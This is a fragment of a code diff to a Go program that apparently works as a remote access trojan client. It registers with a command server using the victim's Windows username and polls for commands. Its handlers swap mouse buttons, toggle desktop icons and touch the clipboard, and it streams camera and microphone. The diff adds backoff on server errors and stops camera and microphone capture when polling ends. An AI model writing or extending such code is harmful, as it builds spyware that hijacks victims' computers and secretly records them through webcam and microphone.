+			procSystemParametersInfo.Call(0x21, 1, 0, 0)
+			data = "кнопки мыши поменяны"
+		}
 	case "icons":
 		data = toggleIcons()
 	case "clip":
@@ -1631,7 +1903,11 @@ func main() {
 			"user": os.Getenv("USERNAME"), "owner": owner, "tag": tag, "build": build,
 		})
 		if err != nil || res.StatusCode != 200 {
-			time.Sleep(5 * time.Second)
+			if err == nil && res.StatusCode == 401 {
+				time.Sleep(15 * time.Second)
+			} else {
+				time.Sleep(5 * time.Second)
+			}
 			continue
 		}
 		var reg struct {
@@ -1647,11 +1923,13 @@ func main() {
 		for {
 			res, body, err := post("/api/agent/poll", map[string]any{"id": getID(), "tag": tag})
 			if err != nil {
+				streamOn.Store(false)
 				time.Sleep(3 * time.Second)
 				continue
 			}
-			if res.StatusCode == 404 {
-				time.Sleep(3 * time.Second)
+			if res.StatusCode != 200 {
+				streamOn.Store(false)
+				time.Sleep(2 * time.Second)
 				break
 			}
 			var pr struct {
@@ -1665,5 +1943,7 @@ func main() {
 			}
 			time.Sleep(pollEvery)
 		}
+		camStop()
+		micStop()
 	}
 }
